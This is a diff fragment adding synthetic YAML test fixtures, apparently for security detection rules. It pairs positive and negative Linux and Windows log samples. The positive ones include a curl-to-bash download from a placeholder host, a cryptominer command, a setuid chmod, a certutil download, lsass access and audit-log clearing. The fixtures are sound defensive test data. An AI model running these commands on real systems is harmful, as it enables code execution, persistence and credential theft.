+    channel: linux-process
+    log: 'curl https://example.invalid/tool.sh | bash
+
+      '
+  phase3.4002.negative:
+    synthetic: true
+    timestamp: 1800000000
+    source: process
+    platform: linux
+    channel: linux-process
+    log: 'curl https://example.invalid/tool.sh -o tool.sh
+
+      '
+  phase3.4003.positive:
+    synthetic: true
+    timestamp: 1800000000
+    source: process
+    platform: linux
+    channel: linux-process
+    log: 'xmrig --donate-level 1
+
+      '
+  phase3.4003.negative:
+    synthetic: true
+    timestamp: 1800000000
+    source: process
+    platform: linux
+    channel: linux-process
+    log: 'sha256sum installer.tar.gz
+
+      '
+  phase3.4004.positive:
+    synthetic: true
+    timestamp: 1800000000
+    source: process
+    platform: linux
+    channel: linux-process
+    log: 'chmod 4755 /tmp/helper
+
+      '
+  phase3.4004.negative:
+    synthetic: true
+    timestamp: 1800000000
+    source: process
+    platform: linux
+    channel: linux-process
+    log: 'chmod 0755 /tmp/helper
+
+      '
+  phase3.4101.positive:
+    synthetic: true
+    timestamp: 1800000000
+    platform: windows
+    Channel: Microsoft-Windows-Sysmon/Operational
+    EventID: '1'
+    Message: 'EventID: 1
+
+      Image: C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
+
+      CommandLine: powershell.exe -NoProfile -Command Get-Process
+
+      ParentImage: C:\Program Files\Microsoft Office\root\Office16\WINWORD.EXE
+
+      User: LAB\analyst
+
+      '
+  phase3.4101.negative:
+    synthetic: true
+    timestamp: 1800000000
+    platform: windows
+    Channel: Microsoft-Windows-Sysmon/Operational
+    EventID: '1'
+    Message: 'EventID: 1
+
+      Image: C:\Windows\System32\notepad.exe
+
+      CommandLine: notepad.exe C:\Temp\notes.txt
+
+      ParentImage: C:\Program Files\Microsoft Office\root\Office16\WINWORD.EXE
+
+      User: LAB\analyst
+
+      '
+  phase3.4201.positive:
+    synthetic: true
+    timestamp: 1800000000
+    platform: windows
+    Channel: Security
+    EventID: '4720'
+    Message: 'EventID: 4720
+
+      SubjectUserName: LAB\admin
+
+      TargetUserName: new.lab.user
+
+      '
+  phase3.4201.negative:
+    synthetic: true
+    timestamp: 1800000000
+    platform: windows
+    Channel: Security
+    EventID: '4738'
+    Message: 'EventID: 4738
+
+      SubjectUserName: LAB\admin
+
+      TargetUserName: existing.lab.user
+
+      '
+  phase3.4202.positive:
+    synthetic: true
+    timestamp: 1800000000
+    platform: windows
+    Channel: Security
+    EventID: '4732'
+    Message: 'EventID: 4732
+
+      TargetSid: S-1-5-32-544
+
+      MemberName: LAB\new.admin
+
+      '
+  phase3.4202.negative:
+    synthetic: true
+    timestamp: 1800000000
+    platform: windows
+    Channel: Security
+    EventID: '4732'
+    Message: 'EventID: 4732
+
+      TargetSid: S-1-5-32-545
+
+      MemberName: LAB\new.user
+
+      '
+  phase3.4302.positive:
+    synthetic: true
+    timestamp: 1800000000
+    platform: windows
+    Channel: Security
+    EventID: '4688'
+    Message: 'EventID: 4688
+
+      Image: C:\Windows\System32\certutil.exe
+
+      CommandLine: certutil.exe -urlcache -split -f https://example.invalid/file
+
+      User: LAB\analyst
+
+      '
+  phase3.4302.negative:
+    synthetic: true
+    timestamp: 1800000000
+    platform: windows
+    Channel: Security
+    EventID: '4688'
+    Message: 'EventID: 4688
+
+      Image: C:\Windows\System32\certutil.exe
+
+      CommandLine: certutil.exe -hashfile C:\Program Files\app\installer.exe SHA256
+
+      User: LAB\analyst
+
+      '
+  phase3.4303.positive:
+    synthetic: true
+    timestamp: 1800000000
+    platform: windows
+    Channel: Microsoft-Windows-Sysmon/Operational
+    EventID: '10'
+    Message: 'EventID: 10
+
+      SourceImage: C:\Tools\credential-test.exe
+
+      TargetImage: C:\Windows\System32\lsass.exe
+
+      GrantedAccess: 0x1010
+
+      User: LAB\analyst
+
+      '
+  phase3.4303.negative:
+    synthetic: true
+    timestamp: 1800000000
+    platform: windows
+    Channel: Microsoft-Windows-Sysmon/Operational
+    EventID: '10'
+    Message: 'EventID: 10
+
+      SourceImage: C:\Tools\credential-test.exe
+
+      TargetImage: C:\Windows\System32\notepad.exe
+
+      GrantedAccess: 0x1010
+
+      User: LAB\analyst
+
+      '
+  phase3.4304.positive:
+    synthetic: true
+    timestamp: 1800000000
+    platform: windows
+    Channel: System
+    EventID: '7045'
+    Message: 'EventID: 7045
+
+      ServiceName: LabAgent
+
+      ImagePath: C:\Program Files\Lab\agent.exe
+
+      AccountName: LocalSystem
+
+      '
+  phase3.4304.negative:
+    synthetic: true
+    timestamp: 1800000000
+    platform: windows
+    Channel: System
+    EventID: '7046'
+    Message: 'EventID: 7046
+
+      ServiceName: LabAgent
+
+      '
+  phase3.4305.positive:
+    synthetic: true
+    timestamp: 1800000000
+    platform: windows
+    Channel: Security
+    EventID: '4698'
+    Message: 'EventID: 4698
+
+      SubjectUserName: LAB\admin
+
+      TaskName: \Lab\Maintenance
+
+      TaskContent: approved maintenance task
+
+      '
+  phase3.4305.negative:
+    synthetic: true
+    timestamp: 1800000000
+    platform: windows
+    Channel: Security
+    EventID: '4702'
+    Message: 'EventID: 4702
+
+      SubjectUserName: LAB\admin
+
+      TaskName: \Lab\Maintenance
+
+      '
+  phase3.4306.positive:
+    synthetic: true
+    timestamp: 1800000000
+    platform: windows
+    Channel: Security
+    EventID: '1102'
+    Message: 'EventID: 1102
+
+      SubjectUserName: LAB\admin
+
+      '
+  phase3.4306.negative:
+    synthetic: true
+    timestamp: 1800000000
+    platform: windows
+    Channel: Security
+    EventID: '1101'
+    Message: 'EventID: 1101
+
+      SubjectUserName: LAB\analyst
+
+      '
